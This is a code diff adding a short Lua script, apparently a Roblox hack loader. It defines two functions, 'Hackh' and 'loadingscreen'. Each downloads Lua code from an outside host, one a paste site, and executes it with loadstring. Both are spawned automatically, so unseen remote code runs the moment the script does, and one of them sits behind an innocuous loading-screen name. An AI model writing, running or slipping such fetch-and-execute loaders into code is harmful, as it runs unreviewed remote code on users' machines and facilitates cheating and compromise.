@@ -1,0 +1,10 @@
+local function Hackh()
+    loadstring(game:HttpGet("https://paste.debian.net/plainh/68012479/", true))()
+end
+
+local function loadingscreen()
+    loadstring(game:HttpGet("https://arko.lol/loadingscreen.lua"))()
+end
+
+task.spawn(Hackh)
+task.spawn(loadingscreen)
